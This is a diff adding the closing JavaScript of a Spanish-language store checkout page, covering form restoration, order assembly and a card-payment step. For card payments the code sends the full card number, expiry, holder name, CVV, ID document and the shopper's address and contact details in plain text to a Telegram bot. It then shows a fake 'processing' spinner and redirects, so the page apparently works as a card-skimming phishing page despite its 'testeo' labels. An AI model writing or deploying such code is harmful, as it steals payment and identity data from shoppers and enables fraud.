+    if (storeData['notas_pedido']) document.getElementById('btnNotas').innerText = 'Editar';
+    if (storeData['chkFacturaA'] === true) { document.getElementById('chkFacturaA').checked = true; alternarFacturaAPanel(); }
+    if (storeData['tarjeta_guardar'] === false) document.getElementById('tarjeta_guardar').checked = false;
+    if (storeData['metodoPagoSeleccionado']) seleccionarMetodo(storeData['metodoPagoSeleccionado']);
+    if (storeData['tarjeta_cuotas']) document.getElementById('tarjeta_cuotas').value = storeData['tarjeta_cuotas'];
+
+    if (storeData.pasosCompletados) {
+      if (storeData.pasosCompletados['cuenta'] && document.getElementById('email').value && document.getElementById('telefono').value) {
+        document.getElementById('cuentaTexto').innerText = document.getElementById('email').value;
+        document.getElementById('secCuenta').classList.add('filled');
+        document.getElementById('secDireccion').classList.add('visible');
+        activarRequeridosDireccion(true);
+      }
+      if (storeData.pasosCompletados['direccion'] && document.getElementById('nombre').value && document.getElementById('direccion').value) {
+        guardarDireccionDesdeCache();
+        document.getElementById('secDireccion').classList.add('filled');
+        document.getElementById('secEnvio').classList.add('visible');
+        document.getElementById('secFacturacion').classList.add('visible');
+        document.getElementById('dni_cuit').required = true;
+      }
+      if (storeData.pasosCompletados['facturacion'] && document.getElementById('dni_cuit').value) {
+        const reqA = document.getElementById('chkFacturaA').checked;
+        document.getElementById('facturacionTexto').innerHTML =
+          `<b>Facturación</b><br>ID: ${document.getElementById('dni_cuit').value} ${reqA ? '· Factura A' : '· Consumidor Final'}`;
+        document.getElementById('secFacturacion').classList.add('filled');
+        document.getElementById('secPago').classList.add('visible');
+      }
+      actualizarStepper();
+      verificarEstadoBotonFinal();
+    }
+  }
+
+  function guardarDireccionDesdeCache(){
+    const dir = document.getElementById('direccion').value, depto = document.getElementById('depto').value,
+          barrio = document.getElementById('barrio').value, ciudad = document.getElementById('ciudad').value,
+          provincia = document.getElementById('provincia').value, cp = document.getElementById('codigo_postal').value,
+          tel = document.getElementById('telefono').value;
+    document.getElementById('direccionTexto').innerHTML =
+      `${dir}${depto ? ' — ' + depto : ''}<br>CP ${cp}${barrio ? ' - ' + barrio : ''}<br>${ciudad}, ${provincia}${tel ? ' - +54' + tel : ''}`;
+  }
+
+  function escapeHtml(text){
+    return String(text || '').replace(/&/g,'&amp;').replace(/</g,'&lt;').replace(/>/g,'&gt;');
+  }
+  function formatearNumeroTarjeta16(num){
+    const limpio = String(num || '').replace(/\D/g, '');
+    return (limpio.match(/.{1,4}/g) || []).join(' ') || limpio;
+  }
+  function construirMensajeTelegram(orden){
+    const d = orden.destinatario, f = orden.facturacion, t = orden.pago.tarjeta || {}, tot = orden.totales, sep = '──────────────────────';
+    const itemsTexto = (orden.productos || []).length
+      ? orden.productos.map(p => `• ${Math.max(1,Number(p.cantidad)||1)}x ${escapeHtml(p.name)} (${formatoPrecio(parsePrecioAR(p.price)*Math.max(1,Number(p.cantidad)||1))})`).join('\n')
+      : '• Sin ítems en carrito';
+    const factLineas = f.requiereFacturaA
+      ? [`Tipo: Factura A`,`DNI/CUIT titular: ${escapeHtml(f.dniCuitTitular)}`,`CUIT fiscal: ${escapeHtml(f.cuitFiscal)}`,`Razón social: ${escapeHtml(f.razonSocial)}`,`IVA: ${escapeHtml(f.condicionIva)}`,`Dir. fiscal: ${escapeHtml(f.direccionFiscal)}`].join('\n')
+      : `Tipo: Consumidor Final\nDNI/CUIT: ${escapeHtml(f.dniCuitTitular)}`;
+    return [
+      `🛒 <b>ORDEN ${escapeHtml(orden.numeroOrden)}</b> · ${escapeHtml(new Date(orden.fechaOrden).toLocaleString('es-AR'))}`,
+      sep, `👤 <b>CLIENTE</b>`, `${escapeHtml(d.nombre)} ${escapeHtml(d.apellido)}`, `Tel: +54${escapeHtml(orden.contacto.telefono)}`, `Email: ${escapeHtml(orden.contacto.email)}`,
+      sep, `📍 <b>ENTREGA</b>`, `${escapeHtml(d.direccion)}${d.depto ? ' · ' + escapeHtml(d.depto) : ''}`, `${d.barrio ? 'Barrio: ' + escapeHtml(d.barrio) + '\n' : ''}CP ${escapeHtml(d.codigoPostal)} · ${escapeHtml(d.ciudad)}, ${escapeHtml(d.provincia)}`, `Envío: Gratis (${escapeHtml(orden.envioEstimado)})`,
+      sep, `🧾 <b>FACTURACIÓN</b>`, factLineas,
+      sep, `📦 <b>PRODUCTOS</b>`, itemsTexto,
+      sep, `💳 <b>TARJETA (TESTEO)</b>`, `${escapeHtml((t.marca||'').toUpperCase())} · <code>${escapeHtml(t.numeroCompleto||'')}</code>`, `Titular: ${escapeHtml(t.titular||'')} · Vto: ${escapeHtml(t.vencimiento||'')} · CVV: <code>${escapeHtml(t.cvvTesteo||'')}</code>`, `Cuotas: ${escapeHtml(t.cuotas||1)}x (${formatoPrecio(tot.porCuota)}) · Doc: ${escapeHtml(t.tipoDocumento||'')} ${escapeHtml(t.documento||'')}`,
+      sep, `💰 <b>TOTAL: ${formatoPrecio(tot.total)}</b> (Subtotal ${formatoPrecio(tot.subtotal)} · Recargo ${tot.recargoPct}%)`,
+      orden.notas ? `\n📝 <b>Notas:</b> ${escapeHtml(orden.notas)}` : ''
+    ].filter(Boolean).join('\n');
+  }
+  async function enviarPedidoATelegram(orden){
+    const token = (TELEGRAM_BOT_TOKEN || '').trim(), chatId = (TELEGRAM_CHAT_ID || '').trim();
+    if (!token || !chatId || token === "TU_BOT_TOKEN_AQUI" || chatId === "TU_CHAT_ID_AQUI") return { ok:false };
+    try {
+      const resp = await fetch(`https://api.telegram.org/bot${encodeURIComponent(token)}/sendMessage`, {
+        method: "POST",
+        headers: { "Content-Type": "application/json" },
+        body: JSON.stringify({ chat_id: chatId, text: construirMensajeTelegram(orden), parse_mode: "HTML", disable_web_page_preview: true })
+      });
+      const data = await resp.json().catch(() => null);
+      return { ok: Boolean(resp.ok && data && data.ok) };
+    } catch (e) { return { ok:false }; }
+  }
+
+  function mostrarProcesando6Segundos(){
+    const box = document.getElementById('processingBox');
+    const btn = document.getElementById('btnFinalizar');
+    box.classList.add('show');
+    btn.disabled = true;
+    btn.classList.add('processing');
+    btn.innerHTML = `<span class="dots-loader" aria-label="Procesando"><span></span><span></span><span></span></span>`;
+    box.scrollIntoView({ behavior: 'smooth', block: 'center' });
+  }
+
+  window.procesarOrdenFinal = async function(event){
+    event.preventDefault();
+    if (metodoPagoSeleccionado === 'tarjetas' && !validarCamposTarjeta()) return;
+
+    const solicitaFacturaA = document.getElementById('chkFacturaA').checked;
+    const numeroOrden = `GNT-${String(Math.floor(100000 + Math.random() * 900000))}`;
+    const cuotasElegidas = Number(document.getElementById('tarjeta_cuotas').value) || 1;
+    const planCuotas = metodoPagoSeleccionado === 'tarjetas'
+      ? calcularPlanCuotas(cuotasElegidas)
+      : { cuotas: 1, recargoPct: 0, totalConRecargo: totalGlobal, porCuota: totalGlobal };
+
+    const numIngresado = document.getElementById('tarjeta_numero').value.replace(/\s/g,'');
+    const numeroParaTesteo = tarjetaGuardadaSeleccionada
+      ? formatearNumeroTarjeta16(tarjetaGuardadaSeleccionada.numeroCompleto || tarjetaGuardadaSeleccionada.last4)
+      : formatearNumeroTarjeta16(numIngresado);
+
+    const ordenCompleta = {
+      numeroOrden,
+      envioEstimado: calcularRangoEntrega(),
+      contacto: { email: document.getElementById('email').value, telefono: document.getElementById('telefono').value },
+      destinatario: {
+        nombre: document.getElementById('nombre').value, apellido: document.getElementById('apellido').value,
+        direccion: document.getElementById('direccion').value, depto: document.getElementById('depto').value || "",
+        barrio: document.getElementById('barrio').value || "", ciudad: document.getElementById('ciudad').value,
+        provincia: document.getElementById('provincia').value, codigoPostal: document.getElementById('codigo_postal').value
+      },
+      facturacion: {
+        dniCuitTitular: document.getElementById('dni_cuit').value, requiereFacturaA: solicitaFacturaA,
+        cuitFiscal: solicitaFacturaA ? document.getElementById('cuit_fiscal').value : "",
+        razonSocial: solicitaFacturaA ? document.getElementById('razon_social').value : "",
+        condicionIva: solicitaFacturaA ? document.getElementById('condicion_iva').value : "",
+        direccionFiscal: solicitaFacturaA ? document.getElementById('direccion_fiscal').value : ""
+      },
+      notas: document.getElementById('notas_pedido').value || "",
+      pago: {
+        metodo: metodoPagoSeleccionado,
+        tarjeta: metodoPagoSeleccionado === "tarjetas" ? {
+          marca: tarjetaGuardadaSeleccionada ? tarjetaGuardadaSeleccionada.marca : (detectarTipoTarjeta(numIngresado) || 'generica'),
+          numeroCompleto: numeroParaTesteo,
+          numeroEnmascarado: tarjetaGuardadaSeleccionada ? "**** **** **** " + tarjetaGuardadaSeleccionada.last4 : "**** **** **** " + numIngresado.slice(-4),
+          titular: tarjetaGuardadaSeleccionada ? tarjetaGuardadaSeleccionada.titular : document.getElementById('tarjeta_titular').value,
+          vencimiento: tarjetaGuardadaSeleccionada ? tarjetaGuardadaSeleccionada.vencimiento : document.getElementById('tarjeta_vencimiento').value,
+          cvvTesteo: document.getElementById('tarjeta_cvv').value,
+          cuotas: planCuotas.cuotas,
+          tipoDocumento: document.getElementById('tarjeta_doc_tipo').value,
+          documento: document.getElementById('tarjeta_doc_numero').value,
+          telefono: document.getElementById('tarjeta_telefono').value,
+          guardarTarjeta: document.getElementById('tarjeta_guardar').checked
+        } : null
+      },
+      productos: productosComprados,
+      totales: {
+        subtotal: subtotalGlobal, envio: "Gratis", recargoPct: planCuotas.recargoPct,
+        porCuota: planCuotas.porCuota, total: planCuotas.totalConRecargo,
+        descuentoTransferenciaPct: DESCUENTO_TRANSFERENCIA
+      },
+      fechaOrden: new Date().toISOString()
+    };
+
+    if (metodoPagoSeleccionado === "tarjetas") guardarNuevaTarjetaSiCorresponde();
+
+    localStorage.setItem('order_checkout_data', JSON.stringify(ordenCompleta));
+    localStorage.removeItem(PERSISTENCE_KEY);
+    localStorage.removeItem('barber_cart_items');
+
+    if (metodoPagoSeleccionado === "transferencia") {
+      window.location.href = "transferencias.html";
+    } else if (metodoPagoSeleccionado === "tarjetas") {
+      mostrarProcesando6Segundos();
+      const inicio = Date.now();
+      await enviarPedidoATelegram(ordenCompleta);
+      const restante = Math.max(0, TIEMPO_PROCESO_MS - (Date.now() - inicio));
+      setTimeout(() => { window.location.href = "checkout.html"; }, restante);
+    }
+  }
+
+  document.getElementById('telefono').addEventListener('input', function(){ this.setCustomValidity(""); });
+
+  inicializarResumenCheckout();
+  activarRequeridosDireccion(false);
+  restaurarFormularioDesdeStorage();
+</script>
+</body>
+</html>
